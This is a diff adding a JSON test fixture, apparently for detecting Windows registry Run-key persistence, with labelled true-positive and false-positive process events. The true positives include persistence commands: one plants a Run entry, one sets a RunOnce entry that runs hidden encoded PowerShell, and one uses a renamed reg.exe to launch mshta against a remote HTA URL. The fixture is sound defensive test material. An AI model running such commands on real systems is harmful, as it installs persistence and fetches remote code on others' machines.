@@ -1,0 +1,37 @@
+{
+  "tp": [
+    {
+      "Image": "C:\\Windows\\System32\\reg.exe",
+      "CommandLine": "reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v Updater /t REG_SZ /d \"C:\\Users\\jdoe\\AppData\\Local\\upd.exe\" /f",
+      "ParentImage": "C:\\Windows\\System32\\cmd.exe"
+    },
+    {
+      "Image": "C:\\Windows\\System32\\reg.exe",
+      "CommandLine": "reg add HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\RunOnce /v x /d \"powershell -w hidden -enc SQBFAFgA\" /f",
+      "ParentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+    },
+    {
+      "Image": "C:\\Users\\Public\\r.exe",
+      "OriginalFileName": "reg.exe",
+      "CommandLine": "r.exe add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v svc /d \"mshta http://198.51.100.9/a.hta\" /f",
+      "ParentImage": "C:\\Windows\\System32\\cmd.exe"
+    }
+  ],
+  "fp": [
+    {
+      "Image": "C:\\Windows\\System32\\reg.exe",
+      "CommandLine": "reg add HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run /v SecurityHealth /d \"C:\\Program Files\\Windows Defender\\MSASCuiL.exe\" /f",
+      "ParentImage": "C:\\Windows\\System32\\msiexec.exe"
+    },
+    {
+      "Image": "C:\\Windows\\System32\\reg.exe",
+      "CommandLine": "reg query HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run",
+      "ParentImage": "C:\\Windows\\System32\\cmd.exe"
+    },
+    {
+      "Image": "C:\\Windows\\System32\\reg.exe",
+      "CommandLine": "reg add HKCU\\Software\\Policies\\Microsoft\\Windows\\PowerShell /v ExecutionPolicy /d RemoteSigned /f",
+      "ParentImage": "C:\\Windows\\System32\\cmd.exe"
+    }
+  ]
+}
